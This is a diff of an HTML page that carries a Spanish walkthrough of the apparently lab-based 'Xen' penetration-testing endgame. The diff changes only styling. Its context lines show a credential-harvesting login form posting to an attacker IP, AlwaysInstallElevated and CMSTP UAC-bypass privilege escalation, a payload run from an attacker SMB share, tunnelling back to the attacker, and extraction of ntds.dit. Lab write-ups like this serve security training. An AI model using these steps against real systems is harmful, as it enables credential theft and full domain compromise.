@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -280,12 +279,12 @@ Target domain ............ humongousretail.com
 </code></pre></div></div><br>
 
 <p class="plain-text">Después de copiar el <code class="language-plaintext highlighter-rouge">codigo</code> fuente en <code class="language-plaintext highlighter-rouge">auth</code> como <code class="language-plaintext highlighter-rouge">index.html</code> podemos ver que los datos que recibe en el <code class="language-plaintext highlighter-rouge">login</code> los envia a el <code class="language-plaintext highlighter-rouge">login.aspx</code> por el método <code class="language-plaintext highlighter-rouge">post</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="html"><div class="highlight"><pre class="highlight">
 <code><span class="p">&lt</span><span class="o">form </span><span class="na">method=</span><span class="p">"</span><span class="s">post</span><span class="p">"</span><span class="na"> action=</span><span class="p">"</span><span class="s">login.aspx</span><span class="p">" </span><span class="na">name=</span><span class="p">"</span><span class="s">CitrixForm</span><span class="p">"</span><span class="na"> autocomplete=</span><span class="p">"</span><span class="s">off</span><span class="p">">  </span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos cambiarlo para cuando visiten nuestro <code class="language-plaintext highlighter-rouge">login</code> los datos enviados en en login se envien por el método <code class="language-plaintext highlighter-rouge">get</code> a el aspx pero al <code class="language-plaintext highlighter-rouge">aspx</code> de nuestra dirección ip</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="html"><div class="highlight"><pre class="highlight">
 <code><span class="p">&lt</span><span class="o">form </span><span class="na">method=</span><span class="p">"</span><span class="s">get</span><span class="p">"</span><span class="na"> action=</span><span class="p">"</span><span class="s">http://10.10.14.10/login.aspx</span><span class="p">"</span><span class="na"> name=</span><span class="p">"</span><span class="s">CitrixForm</span><span class="p">"</span><span class="na"> autocomplete=</span><span class="p">"</span><span class="s">off</span><span class="p">">  </span>
 </code></pre></div></div><br>
 
@@ -383,7 +382,7 @@ pmorgan : Summer1Summer!</span>
 <a href="/endgames/xen/10.png" target="_blank"><div><p><img src="/endgames/xen/10.png"></p></div></a>
 
 <p class="plain-text">Para buscar posibles formas de escañar subimos e importamos el modulo <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1">PowerUp</a>, al correr todos los checks nos muestra que es vulnerable al <code class="language-plaintext highlighter-rouge">AlwaysInstallElevated</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\pmorgan\Desktop> </span><span class="am">Import-Module</span><span class="p"> .\PowerUp.ps1
 PS C:\Users\pmorgan\Desktop> </span><span class="am">Invoke-AllChecks</span><span class="p">
 
@@ -412,7 +411,7 @@ PS C:\Users\pmorgan\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">También nos dice como explotarlo, al ejecutar <code class="language-plaintext highlighter-rouge">Write-UserAddMSI</code> nos crea un msi</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\pmorgan\Desktop> </span><span class="am">Write-UserAddMSI  </span><span class="p">
 
 OutputPath                                   
@@ -426,7 +425,7 @@ PS C:\Users\pmorgan\Desktop></span>
 <a href="/endgames/xen/23.png" target="_blank"><div><p><img src="/endgames/xen/23.png"></p></div></a>
 
 <p class="plain-text">Usando <code class="language-plaintext highlighter-rouge">runas</code> podemos ejecutar una powershell como el usuario <code class="language-plaintext highlighter-rouge">backdoor</code> que hemos creado el cual deberia ser <code class="language-plaintext highlighter-rouge">administrador</code> local del equipo vdesktop3</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\Users\pmorgan\Desktop></span><span class="am">runas </span><span class="p">/user:backdoor powershell.exe
 Enter the password for backdoor: password123#
 Attempting to start powershell -ep bypass as user "VDESKTOP3\backdoor" ...  
@@ -437,7 +436,7 @@ C:\Users\pmorgan\Desktop></span>
 <a href="/endgames/xen/24.png" target="_blank"><div><p><img src="/endgames/xen/24.png"></p></div></a>
 
 <p class="plain-text">Sin embargo aunque el usuario pertenece al grupo local <code class="language-plaintext highlighter-rouge">Administrators</code> al listar los <code class="language-plaintext highlighter-rouge">privilegios</code> que tiene, son muy limitados, igual que cualquier otro usuario</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Windows\system32> </span><span class="am">net </span><span class="p">user backdoor | </span><span class="am">Select-String </span><span class="p">Group
 
 Local Group Memberships      *Administrators       
@@ -461,7 +460,7 @@ PS C:\Windows\system32></span>
 
 
 <p class="plain-text">Despues de buscar un poco llegamos a un <a href="https://0x00-0x00.github.io/research/2018/10/31/How-to-bypass-UAC-in-newer-Windows-versions.html">articulo</a> que nos explica como bypassear el <code class="language-plaintext highlighter-rouge">UAC</code>, para esto basta con subir el archivo <code class="language-plaintext highlighter-rouge">source.cs</code> y seguir los pasos que indica</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\backdoor\Desktop> </span><span class="am">Add-Type</span><span class="c1"> -TypeDefinition </span><span class="p">([IO.File]::ReadAllText(</span><span class="az">"</span><span class="ve">$pwd</span><span class="az">\Source.cs"</span><span class="p">)) </span><span class="c1">-ReferencedAssemblies </span><span class="az">"System.Windows.Forms" </span><span class="c1">-OutputAssembly </span><span class="az">"CMSTP-UAC-Bypass.dll"  </span><span class="p">
 PS C:\Users\backdoor\Desktop> [Reflection.Assembly]::Load([IO.File]::ReadAllBytes(</span><span class="az">"</span><span class="ve">$pwd</span><span class="az">\CMSTP-UAC-Bypass.dll"</span><span class="p">))
 
@@ -477,7 +476,7 @@ PS C:\Users\backdoor\Desktop></span>
 <p class="plain-text">Al hacerlo se abrira una nueva <code class="language-plaintext highlighter-rouge">cmd</code> con maximos privilegios, podemos ler la <code class="language-plaintext highlighter-rouge">flag</code></p>
 <a href="/endgames/xen/25.png" target="_blank"><div><p><img src="/endgames/xen/25.png"></p></div></a>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\Windows\system32></span><span class="am">type </span><span class="p">C:\Users\Administrator\Desktop\flag.txt  
 XEN{7ru573d_1n574ll3r5}
 C:\Windows\system32></span>
@@ -524,7 +523,7 @@ lport => 443
 </code></pre></div></div><br>
 
 <p class="plain-text">Desde la <code class="language-plaintext highlighter-rouge">cmd</code> que tenemos como el usuario <code class="language-plaintext highlighter-rouge">pmorgan</code> ejecutamos el archivo malicioso <code class="language-plaintext highlighter-rouge">shell.exe</code> desde el recurso <code class="language-plaintext highlighter-rouge">smb</code> compartido <code class="language-plaintext highlighter-rouge">user</code> que hemos creado</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\Users\pmorgan\Desktop></span><span class="am">\\10.10.14.10\user\shell.exe</span><span class="p">  
 
 C:\Users\pmorgan\Desktop></span>
@@ -627,7 +626,7 @@ C:\Users\Administrator\Desktop></span>
 <h4 class="post-title">XEN{l364cy_5pn5_ftw}</h4><br>
 
 <p class="plain-text">Antes iniciemos por hacernos una idea de la <code class="language-plaintext highlighter-rouge">red</code>, al hacer un simple <code class="language-plaintext highlighter-rouge">ping</code> a el computername <code class="language-plaintext highlighter-rouge">DC</code> podemos ver su dirección <code class="language-plaintext highlighter-rouge">Ipv4</code> bajo la <code class="language-plaintext highlighter-rouge">172.16.249.*</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\Windows\system32></span><span class="am">ping </span><span class="p">-n 1 dc
 
 Pinging DC.htb.local [172.16.249.200] with 32 bytes of data:  
@@ -642,7 +641,7 @@ C:\Windows\system32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos hacer lo mismo con los demas <code class="language-plaintext highlighter-rouge">hostnames</code> para ver su Ipv4 como <code class="language-plaintext highlighter-rouge">citrix</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\Windows\system32></span><span class="am">ping</span><span class="p"> -n 1 citrix
 
 Pinging citrix.htb.local [172.16.249.201] with 32 bytes of data:  
@@ -657,7 +656,7 @@ C:\Windows\system32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Después de haber enumerado todos los <code class="language-plaintext highlighter-rouge">hosts</code> nos queda uno, <code class="language-plaintext highlighter-rouge">NetScaler</code> el cual por logica podemos saber que es el <code class="language-plaintext highlighter-rouge">.202</code> y devuelve <code class="language-plaintext highlighter-rouge">64</code> de ttl, puede ser <code class="language-plaintext highlighter-rouge">Linux</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\Windows\system32></span><span class="am">ping</span><span class="p"> -n 1 172.16.249.202
 
 Pinging 172.16.249.202 with 32 bytes of data:
@@ -684,7 +683,7 @@ C:\Windows\system32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para tener conexion desde nuestro equipo podemos usar <a href="https://github.com/nicocha30/ligolo-ng/">ligolo-ng</a> usando el <code class="language-plaintext highlighter-rouge">agent</code> para conectarnos a nuestro equipo por el puerto <code class="language-plaintext highlighter-rouge">11601</code> que nos marca el <code class="language-plaintext highlighter-rouge">proxy</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\Users\Administrator\Desktop> </span><span class="am">.\agent.exe</span><span class="p"> -connect 10.10.14.10:11601 -ignore-cert  </span>
 </code></pre></div></div><br>
 
@@ -733,7 +732,7 @@ rtt min/avg/max/mdev = 272.401/272.401/272.401/0.000 ms</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Haciendo uso del modulo <a href="https://github.com/BloodHoundAD/BloodHound/blob/master/Collectors/SharpHound.ps1">SharpHound.ps1</a> enumeraremos toda la información del <code class="language-plaintext highlighter-rouge">dominio</code>, esto nos creara un <code class="language-plaintext highlighter-rouge">zip</code> con todos los <code class="language-plaintext highlighter-rouge">json</code> que tienen la información</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">Import-Module </span><span class="p">\\10.10.14.14\user\SharpHound.ps1
 PS C:\ProgramData> </span><span class="am">Invoke-BloodHound </span><span class="c1">-CollectionMethod </span><span class="p">All
 PS C:\ProgramData> </span><span class="am">dir</span><span class="p">
@@ -1187,7 +1186,7 @@ PS C:\Users\backup-svc\Documents></span>
 <a href="/endgames/xen/26.png" target="_blank"><div><p><img src="/endgames/xen/26.png"></p></div></a>
 
 <p class="plain-text">Entre los <code class="language-plaintext highlighter-rouge">privilegios</code> que tiene el usuario <code class="language-plaintext highlighter-rouge">backup-svc</code> esta uno que llama bastante la atanción y este es <code class="language-plaintext highlighter-rouge">SeBackupPrivilege</code> que permite crear <code class="language-plaintext highlighter-rouge">backups</code> del disco</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\backup-svc\Documents> </span><span class="am">whoami </span><span class="p">/priv
 
 PRIVILEGES INFORMATION
@@ -1205,7 +1204,7 @@ SeIncreaseWorkingSetPrivilege Increase a process working set Enabled
 PS C:\Users\backup-svc\Documents></span>
 </code></pre></div></div><br>
 <p class="plain-text">Usando <code class="language-plaintext highlighter-rouge">diskshadow</code> desde la sesión de <code class="language-plaintext highlighter-rouge">RDP</code> podemos crear un tipo de <code class="language-plaintext highlighter-rouge">backup</code> de toda la unidad <code class="language-plaintext highlighter-rouge">C:</code> con el alias <code class="language-plaintext highlighter-rouge">xyz</code> el cual vamos a exponer con la unidad <code class="language-plaintext highlighter-rouge">X:</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\backup-svc> </span><span class="am">diskshadow</span><span class="p">
 Microsoft DiskShadow version 1.0
 Copyright (C) 2013 Microsoft Corporation
@@ -1246,7 +1245,7 @@ DISKSHADOW></span>
 <a href="/endgames/xen/16.png" target="_blank"><div><p><img src="/endgames/xen/16.png"></p></div></a>
 
 <p class="plain-text">Con la función <code class="language-plaintext highlighter-rouge">upload</code> incluida en <code class="language-plaintext highlighter-rouge">evil-winrm</code> podemos subir un par de <a href="https://github.com/giuliano108/SeBackupPrivilege/tree/master/SeBackupPrivilegeCmdLets/bin/Debug">dlls</a> que nos ayudaran a explotar este <code class="language-plaintext highlighter-rouge">privilegio</code>, después los importamos como <code class="language-plaintext highlighter-rouge">modulos</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">upload </span><span class="p">SeBackupPrivilegeCmdLets.dll
 </span><span class="az">
 Info: Uploading SeBackupPrivilegeCmdLets.dll to C:\Users\backup-svc\Documents\SeBackupPrivilegeCmdLets.dll  
@@ -1269,7 +1268,7 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora copiamos los archivos <code class="language-plaintext highlighter-rouge">ntds.dit</code> que contiene los <code class="language-plaintext highlighter-rouge">hashes</code> de todos los usuarios del dominio y <code class="language-plaintext highlighter-rouge">SYSTEM</code> de la copia creada accediendo desde la unidad <code class="language-plaintext highlighter-rouge">X:</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">Copy-FileSeBackupPrivilege </span><span class="p">X:\Windows\NTDS\ntds.dit ntds.dit
 PS C:\ProgramData> </span><span class="am">Copy-FileSeBackupPrivilege </span><span class="p">X:\Windows\System32\Config\SYSTEM SYSTEM  </span>
 </code></pre></div></div><br>
